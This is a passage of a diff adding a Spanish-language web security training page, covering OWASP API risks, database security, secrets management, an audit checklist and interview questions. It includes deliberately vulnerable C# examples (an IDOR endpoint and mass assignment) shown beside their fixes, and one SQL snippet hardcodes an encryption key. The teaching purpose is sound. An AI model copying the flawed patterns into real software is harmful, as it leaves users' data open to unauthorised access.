+        <tr><td>Broken Object Level Authorization (BOLA/IDOR)</td><td>El endpoint no verifica que el usuario es dueño del objeto solicitado (ej: GET /pedidos/123 sin verificar ownership)</td></tr>
+        <tr><td>Broken Authentication</td><td>JWT mal validado, sesiones sin expiración, credenciales débiles</td></tr>
+        <tr><td>Broken Object Property Level Authorization</td><td>Mass assignment: el cliente puede modificar campos que no debería (ej: rol="admin" en el body)</td></tr>
+        <tr><td>Unrestricted Resource Consumption</td><td>Sin límites de tamaño de payload, paginación, o rate limiting</td></tr>
+        <tr><td>Broken Function Level Authorization</td><td>Endpoints administrativos accesibles sin verificar rol</td></tr>
+        <tr><td>Server Side Request Forgery</td><td>La API hace requests a URLs proporcionadas por el cliente sin validar</td></tr>
+        <tr><td>Security Misconfiguration</td><td>CORS permisivo, verbose error messages, debug endpoints expuestos</td></tr>
+      </table>
+
+<pre data-lang="C#"><code><span class="cm">// ❌ IDOR: cualquier usuario autenticado puede ver cualquier pedido</span>
+[<span class="at">HttpGet</span>(<span class="st">"{id}"</span>)]
+<span class="kw">public async</span> <span class="ty">Task</span>&lt;<span class="ty">IActionResult</span>&gt; <span class="fn">ObtenerPedido</span>(<span class="kw">int</span> id)
+{
+    <span class="kw">var</span> pedido = <span class="kw">await</span> _repo.<span class="fn">ObtenerPorIdAsync</span>(id);
+    <span class="kw">return</span> <span class="fn">Ok</span>(pedido);  <span class="cm">// ❌ sin verificar ownership</span>
+}
+
+<span class="cm">// ✅ Verificar ownership explícitamente</span>
+[<span class="at">HttpGet</span>(<span class="st">"{id}"</span>)]
+<span class="kw">public async</span> <span class="ty">Task</span>&lt;<span class="ty">IActionResult</span>&gt; <span class="fn">ObtenerPedido</span>(<span class="kw">int</span> id)
+{
+    <span class="kw">var</span> usuarioId = User.<span class="fn">GetUserId</span>();  <span class="cm">// del JWT/claims</span>
+    <span class="kw">var</span> pedido = <span class="kw">await</span> _repo.<span class="fn">ObtenerPorIdAsync</span>(id);
+
+    <span class="kw">if</span> (pedido == <span class="kw">null</span>) <span class="kw">return</span> <span class="fn">NotFound</span>();
+    <span class="kw">if</span> (pedido.ClienteId != usuarioId && !User.<span class="fn">IsInRole</span>(<span class="st">"Admin"</span>))
+        <span class="kw">return</span> <span class="fn">Forbid</span>();  <span class="cm">// ✅ 403 si no es el dueño ni admin</span>
+
+    <span class="kw">return</span> <span class="fn">Ok</span>(pedido);
+}
+
+<span class="cm">// ❌ Mass Assignment: bind directo del request a la entidad</span>
+[<span class="at">HttpPut</span>(<span class="st">"{id}"</span>)]
+<span class="kw">public async</span> <span class="ty">Task</span> <span class="fn">Actualizar</span>(<span class="kw">int</span> id, <span class="ty">Usuario</span> usuario)  <span class="cm">// ❌ acepta CUALQUIER campo, incluido "Rol"</span>
+{ <span class="cm">/* ... */</span> }
+
+<span class="cm">// ✅ DTO explícito con solo los campos permitidos</span>
+<span class="kw">public record</span> <span class="ty">ActualizarPerfilDto</span>(<span class="ty">string</span> Nombre, <span class="ty">string</span> Telefono);
+[<span class="at">HttpPut</span>(<span class="st">"{id}"</span>)]
+<span class="kw">public async</span> <span class="ty">Task</span> <span class="fn">Actualizar</span>(<span class="kw">int</span> id, <span class="ty">ActualizarPerfilDto</span> dto) { <span class="cm">/* ... */</span> }
+
+<span class="cm">// Configurar CORS de forma restrictiva</span>
+builder.Services.<span class="fn">AddCors</span>(options =>
+{
+    options.<span class="fn">AddPolicy</span>(<span class="st">"Default"</span>, policy =>
+        policy.<span class="fn">WithOrigins</span>(<span class="st">"https://miapp.com"</span>)  <span class="cm">// ❌ nunca usar AllowAnyOrigin() en prod</span>
+              .<span class="fn">WithMethods</span>(<span class="st">"GET"</span>, <span class="st">"POST"</span>, <span class="st">"PUT"</span>, <span class="st">"DELETE"</span>)
+              .<span class="fn">WithHeaders</span>(<span class="st">"Content-Type"</span>, <span class="st">"Authorization"</span>)
+              .<span class="fn">AllowCredentials</span>());
+});</code></pre>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 17. SEGURIDAD BD -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="seguridad-db">
+      <h2><span class="section-num">17</span>Seguridad de Bases de Datos</h2>
+      <div class="topic-divider"></div>
+
+<pre data-lang="SQL"><code><span class="cm">-- Principio de mínimo privilegio: usuarios de aplicación limitados</span>
+<span class="kw">CREATE ROLE</span> app_readonly;
+<span class="kw">GRANT SELECT ON ALL TABLES IN SCHEMA</span> public <span class="kw">TO</span> app_readonly;
+
+<span class="kw">CREATE ROLE</span> app_readwrite;
+<span class="kw">GRANT SELECT, INSERT, UPDATE, DELETE ON ALL TABLES IN SCHEMA</span> public <span class="kw">TO</span> app_readwrite;
+<span class="kw">REVOKE TRUNCATE, DROP, ALTER ON ALL TABLES IN SCHEMA</span> public <span class="kw">FROM</span> app_readwrite;
+
+<span class="kw">CREATE USER</span> app_api <span class="kw">WITH PASSWORD</span> <span class="st">'***'</span>;
+<span class="kw">GRANT</span> app_readwrite <span class="kw">TO</span> app_api;
+
+<span class="cm">-- Row Level Security: aislamiento de datos multi-tenant</span>
+<span class="kw">ALTER TABLE</span> pedidos <span class="kw">ENABLE ROW LEVEL SECURITY</span>;
+
+<span class="kw">CREATE POLICY</span> tenant_isolation <span class="kw">ON</span> pedidos
+    <span class="kw">USING</span> (tenant_id = current_setting(<span class="st">'app.current_tenant'</span>)::<span class="kw">int</span>);
+
+<span class="cm">-- Desde la aplicación, antes de cada query:</span>
+<span class="cm">-- SET app.current_tenant = '42';</span>
+<span class="cm">-- Ahora todas las queries solo ven filas del tenant 42, automáticamente</span>
+
+<span class="cm">-- Cifrado de columnas sensibles (pgcrypto)</span>
+<span class="kw">CREATE EXTENSION IF NOT EXISTS</span> pgcrypto;
+
+<span class="kw">INSERT INTO</span> usuarios (email, numero_tarjeta_cifrado)
+<span class="kw">VALUES</span> (<span class="st">'user@ejemplo.com'</span>, pgp_sym_encrypt(<span class="st">'4111111111111111'</span>, <span class="st">'clave_maestra'</span>));
+
+<span class="kw">SELECT</span> pgp_sym_decrypt(numero_tarjeta_cifrado, <span class="st">'clave_maestra'</span>) <span class="kw">FROM</span> usuarios;
+
+<span class="cm">-- SSL obligatorio para conexiones</span>
+<span class="cm">-- pg_hba.conf:</span>
+<span class="cm">-- hostssl  all  all  0.0.0.0/0  md5</span> <span class="cm">-- solo conexiones SSL</span></code></pre>
+
+      <div class="box box-warn">
+        <div class="box-title">⚠️ Datos Sensibles — Qué NO Almacenar Nunca en Texto Plano</div>
+        <ul style="margin:0">
+          <li>Contraseñas → siempre hash con Argon2id/bcrypt</li>
+          <li>Números de tarjeta de crédito → usar tokenización de un proveedor de pagos (Stripe, etc.), nunca almacenarlos directamente (PCI-DSS)</li>
+          <li>Números de seguridad social / DNI → cifrar en reposo si es legalmente necesario almacenarlos</li>
+          <li>Tokens de API de terceros → cifrar o usar un vault (Azure Key Vault, HashiCorp Vault)</li>
+        </ul>
+      </div>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 18. SECRETOS -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="secrets">
+      <h2><span class="section-num">18</span>Gestión de Secretos</h2>
+      <div class="topic-divider"></div>
+
+      <div class="box box-danger">
+        <div class="box-title">🚫 Nunca Hacer Esto</div>
+        <ul style="margin:0">
+          <li>Commitear connection strings, API keys, o passwords en el código fuente (incluso en repos privados).</li>
+          <li>Hardcodear secretos en archivos de configuración versionados.</li>
+          <li>Compartir secretos por Slack, email, o cualquier canal no cifrado.</li>
+          <li>Usar el mismo secreto en desarrollo, staging y producción.</li>
+        </ul>
+      </div>
+
+<pre data-lang="bash"><code><span class="cm"># .gitignore SIEMPRE debe incluir:</span>
+appsettings.Development.json
+appsettings.Production.json
+.env
+*.pfx
+*.key
+
+<span class="cm"># Si un secreto fue commiteado por error: ROTARLO inmediatamente</span>
+<span class="cm"># (cambiar el .gitignore después no elimina el secreto del historial de git)</span></code></pre>
+
+      <h3>Soluciones de Gestión de Secretos</h3>
+      <table>
+        <tr><th>Herramienta</th><th>Características</th></tr>
+        <tr><td>Azure Key Vault</td><td>Gestión centralizada, rotación automática, integración nativa con .NET</td></tr>
+        <tr><td>AWS Secrets Manager</td><td>Rotación automática, integración con IAM</td></tr>
+        <tr><td>HashiCorp Vault</td><td>Multi-cloud, dynamic secrets, leases temporales</td></tr>
+        <tr><td>Kubernetes Secrets</td><td>Básico, requiere cifrado adicional (sealed-secrets, SOPS)</td></tr>
+        <tr><td>.NET User Secrets</td><td>Solo desarrollo local, nunca en producción</td></tr>
+      </table>
+
+<pre data-lang="C#"><code><span class="cm">// Usar Azure Key Vault en ASP.NET Core</span>
+builder.Configuration.<span class="fn">AddAzureKeyVault</span>(
+    <span class="kw">new</span> <span class="ty">Uri</span>($<span class="st">"https://{vaultName}.vault.azure.net/"</span>),
+    <span class="kw">new</span> <span class="ty">DefaultAzureCredential</span>());
+
+<span class="cm">// Los secretos se acceden igual que cualquier configuración</span>
+<span class="kw">var</span> connectionString = builder.Configuration[<span class="st">"DatabaseConnectionString"</span>];
+
+<span class="cm">// User Secrets para desarrollo local (NUNCA en producción)</span>
+<span class="cm">// dotnet user-secrets init</span>
+<span class="cm">// dotnet user-secrets set "ApiKey" "valor-secreto"</span></code></pre>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 19. AUDITORÍA -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="auditoria-sec">
+      <h2><span class="section-num">19</span>Checklist de Auditoría de Seguridad</h2>
+      <div class="topic-divider"></div>
+
+      <div class="check-list">
+        <div class="check-list-title">Autenticación y Sesiones</div>
+        <ul>
+          <li><span class="cl-icon">✅</span>Contraseñas con Argon2id/bcrypt, nunca MD5/SHA-1/SHA-256 directo</li>
+          <li><span class="cl-icon">✅</span>Rate limiting en endpoints de login y recuperación de contraseña</li>
+          <li><span class="cl-icon">✅</span>MFA disponible (idealmente obligatorio para cuentas privilegiadas)</li>
+          <li><span class="cl-icon">✅</span>Tokens de sesión con expiración razonable y rotación</li>
+          <li><span class="cl-icon">✅</span>Bloqueo de cuenta tras N intentos fallidos</li>
+        </ul>
+      </div>
+
+      <div class="check-list">
+        <div class="check-list-title">Comunicación y Cifrado</div>
+        <ul>
+          <li><span class="cl-icon">✅</span>HTTPS obligatorio en todo el sitio (HSTS habilitado)</li>
+          <li><span class="cl-icon">✅</span>TLS 1.2+ únicamente, cipher suites modernos</li>
+          <li><span class="cl-icon">✅</span>Certificados válidos, monitoreados para expiración</li>
+          <li><span class="cl-icon">✅</span>Datos sensibles cifrados en reposo</li>
+        </ul>
+      </div>
+
+      <div class="check-list">
+        <div class="check-list-title">Aplicación y API</div>
+        <ul>
+          <li><span class="cl-icon">✅</span>Validación de entrada en todos los endpoints (whitelist, no blacklist)</li>
+          <li><span class="cl-icon">✅</span>Verificación de ownership/autorización en cada operación (no solo autenticación)</li>
+          <li><span class="cl-icon">✅</span>DTOs explícitos, sin mass assignment de entidades</li>
+          <li><span class="cl-icon">✅</span>CORS configurado restrictivamente</li>
+          <li><span class="cl-icon">✅</span>Headers de seguridad presentes (CSP, X-Frame-Options, etc.)</li>
+          <li><span class="cl-icon">✅</span>Dependencias escaneadas regularmente (Dependabot, Snyk)</li>
+          <li><span class="cl-icon">✅</span>Mensajes de error genéricos, sin stack traces en producción</li>
+        </ul>
+      </div>
+
+      <div class="check-list">
+        <div class="check-list-title">Infraestructura y Operaciones</div>
+        <ul>
+          <li><span class="cl-icon">✅</span>Secretos en vault, nunca en código fuente</li>
+          <li><span class="cl-icon">✅</span>Principio de mínimo privilegio en BD, servicios, contenedores</li>
+          <li><span class="cl-icon">✅</span>Logs de auditoría para acciones sensibles, sin datos sensibles en logs</li>
+          <li><span class="cl-icon">✅</span>Backups cifrados y probados regularmente</li>
+          <li><span class="cl-icon">✅</span>Monitoreo y alertas ante actividad anómala</li>
+          <li><span class="cl-icon">✅</span>Plan de respuesta a incidentes documentado</li>
+        </ul>
+      </div>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 20. ENTREVISTAS -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="interviews">
+      <h2><span class="section-num">20</span>Preguntas de Entrevista</h2>
+      <div class="topic-divider"></div>
+
+      <div class="interview-grid">
+
+        <div class="iq-card" onclick="toggleIQ(this)">
+          <div class="iq-q">¿Por qué SHA-256 no es adecuado para almacenar contraseñas?</div>
+          <div class="iq-a">SHA-256 es un hash de propósito general extremadamente rápido. Esa velocidad es deseable para integridad de archivos, pero es una debilidad para contraseñas: un atacante con GPUs puede probar miles de millones de combinaciones por segundo. Argon2id, bcrypt y PBKDF2 son deliberadamente lentos y/o requieren memoria, haciendo los ataques de fuerza bruta computacionalmente costosos.</div>
+          <span class="iq-toggle">▶ Ver respuesta</span>
+        </div>
+
+        <div class="iq-card" onclick="toggleIQ(this)">
+          <div class="iq-q">¿Qué es IDOR y cómo se previene?</div>
+          <div class="iq-a">Insecure Direct Object Reference: cuando un endpoint usa un identificador proporcionado por el cliente (ej: /pedidos/123) sin verificar que el usuario autenticado tiene permiso sobre ese recurso específico. Se previene verificando ownership explícitamente en cada operación: comparar el ID del recurso con el usuario del JWT/sesión, no solo verificar que está autenticado.</div>
+          <span class="iq-toggle">▶ Ver respuesta</span>
+        </div>
+
+        <div class="iq-card" onclick="toggleIQ(this)">
+          <div class="iq-q">¿Cuál es la diferencia entre cifrado simétrico y asimétrico?</div>
+          <div class="iq-a">Simétrico usa la misma clave para cifrar y descifrar (AES) — rápido pero requiere distribuir la clave de forma segura. Asimétrico usa un par de claves pública/privada (RSA, ECDSA) — resuelve el problema de distribución pero es más lento. En la práctica se combinan: TLS usa asimétrico para intercambiar una clave simétrica efímera, y luego usa esa clave simétrica para cifrar los datos.</div>
+          <span class="iq-toggle">▶ Ver respuesta</span>
+        </div>
+
+        <div class="iq-card" onclick="toggleIQ(this)">
+          <div class="iq-q">¿Cómo previene SameSite=Strict los ataques CSRF?</div>
+          <div class="iq-a">CSRF explota el envío automático de cookies en requests cross-site. SameSite=Strict instruye al navegador a NO enviar la cookie cuando la request se origina desde un dominio distinto, incluso en navegación normal. Esto rompe el vector de ataque porque sin la cookie de sesión, el servidor no reconoce la request como autenticada. SameSite=Lax es un poco más permisivo (permite navegación GET normal).</div>
+          <span class="iq-toggle">▶ Ver respuesta</span>
+        </div>
+
+        <div class="iq-card" onclick="toggleIQ(this)">
+          <div class="iq-q">¿Qué es STRIDE y para qué se usa?</div>
+          <div class="iq-a">STRIDE es un framework de Microsoft para categorizar amenazas durante el threat modeling: Spoofing, Tampering, Repudiation, Information Disclosure, Denial of Service, Elevation of Privilege. Se usa sistemáticamente durante el diseño para identificar qué amenazas aplican a cada componente del sistema y definir mitigaciones específicas antes de escribir código.</div>
+          <span class="iq-toggle">▶ Ver respuesta</span>
+        </div>
+
+        <div class="iq-card" onclick="toggleIQ(this)">
+          <div class="iq-q">¿Por qué es peligroso el algorithm confusion attack en JWT?</div>
+          <div class="iq-a">Si el servidor confía en el header "alg" del propio JWT para decidir cómo validarlo, un atacante puede cambiar de RS256 (firma con clave privada) a HS256 (HMAC con secreto compartido) y usar la clave pública (que es conocida) como si fuera el secreto HMAC. El servidor, validando "según lo que diga el token", aceptaría la firma fraudulenta. Solución: especificar explícitamente el algoritmo esperado en la configuración del servidor, nunca confiar en el header del token.</div>
+          <span class="iq-toggle">▶ Ver respuesta</span>
+        </div>
+
+        <div class="iq-card" onclick="toggleIQ(this)">
+          <div class="iq-q">¿Qué garantiza Forward Secrecy en TLS 1.3?</div>
+          <div class="iq-a">Forward Secrecy garantiza que aunque la clave privada del servidor se vea comprometida en el futuro, las sesiones TLS pasadas siguen siendo seguras porque cada sesión usó una clave efímera generada con Diffie-Hellman, no derivada directamente de la clave privada del servidor. TLS 1.3 hace esto obligatorio para todas las conexiones (en TLS 1.2 era opcional, dependiendo del cipher suite).</div>
+          <span class="iq-toggle">▶ Ver respuesta</span>
+        </div>
+
+        <div class="iq-card" onclick="toggleIQ(this)">
+          <div class="iq-q">¿Qué es Mass Assignment y cómo se previene?</div>
+          <div class="iq-a">Ocurre cuando un endpoint hace bind directo del JSON del request a una entidad de dominio completa, permitiendo que el cliente modifique campos que no debería (ej: enviar "rol":"admin" en un endpoint de actualización de perfil). Se previene usando DTOs explícitos que solo contienen los campos que el cliente debe poder modificar, nunca bindeando directamente a las entidades de dominio o BD.</div>
+          <span class="iq-toggle">▶ Ver respuesta</span>
+        </div>
+
+      </div>
+
+    </section>
+
+  </div>
+</main>
+
+<script>
+const TODOS = document.querySelectorAll('.toc-item[data-id]').length;
+let done_count = 0;
+
+function loadProgress() {
+  try {
+    const saved = JSON.parse(localStorage.getItem('security_module_progress') || '{}');
+    document.querySelectorAll('.toc-item[data-id]').forEach(item => {
+      if (saved[item.dataset.id]) { item.classList.add('done'); done_count++; }
+    });
+    updateProgress();
+  } catch(e) {}
+}
+function saveProgress() {
+  const state = {};
+  document.querySelectorAll('.toc-item[data-id]').forEach(item => {
+    if (item.classList.contains('done')) state[item.dataset.id] = true;
+  });
+  try { localStorage.setItem('security_module_progress', JSON.stringify(state)); } catch(e) {}
+}
+function updateProgress() {
+  const pct = TODOS > 0 ? Math.round((done_count / TODOS) * 100) : 0;
+  document.getElementById('toc-pct').textContent = pct + '%';
+  document.getElementById('toc-fill').style.width = pct + '%';
+}
+document.querySelectorAll('.toc-item[data-id]').forEach(item => {
+  item.addEventListener('click', () => {
+    if (!item.classList.contains('done')) { item.classList.add('done'); done_count++; saveProgress(); updateProgress(); }
+    closeToc();
+    document.querySelectorAll('.toc-item').forEach(i => i.classList.remove('active'));
+    item.classList.add('active');
+  });
+});
+function markAllDone() {
+  document.querySelectorAll('.toc-item[data-id]').forEach(i => i.classList.add('done'));
+  done_count = TODOS; saveProgress(); updateProgress();
+}
+function resetProgress() {
+  document.querySelectorAll('.toc-item[data-id]').forEach(i => i.classList.remove('done'));
+  done_count = 0; try { localStorage.removeItem('security_module_progress'); } catch(e) {} updateProgress();
+}
+function toggleTheme() {
+  const h = document.documentElement;
+  h.setAttribute('data-theme', h.getAttribute('data-theme') === 'dark' ? 'light' : 'dark');
+  try { localStorage.setItem('theme', h.getAttribute('data-theme')); } catch(e) {}
+}
+function openToc() { document.getElementById('toc').classList.add('open'); document.getElementById('toc-overlay').classList.add('show'); }
+function closeToc() { document.getElementById('toc').classList.remove('open'); document.getElementById('toc-overlay').classList.remove('show'); }
+function toggleIQ(card) {
+  card.classList.toggle('open');
+  card.querySelector('.iq-toggle').textContent = card.classList.contains('open') ? '▼ Ocultar' : '▶ Ver respuesta';
+}
+const sections = document.querySelectorAll('.topic-section[id]');
+const observer = new IntersectionObserver(entries => {
+  entries.forEach(entry => {
+    if (entry.isIntersecting) {
+      const id = entry.target.id;
+      document.querySelectorAll('.toc-item').forEach(item => {
+        item.classList.toggle('active', item.getAttribute('href') === '#' + id);
+      });
+    }
+  });
+}, { rootMargin: '-20% 0px -70% 0px' });
+sections.forEach(s => observer.observe(s));
+try { const t = localStorage.getItem('theme'); if (t) document.documentElement.setAttribute('data-theme', t); } catch(e) {}
+loadProgress();
+</script>
+</body>
+</html>
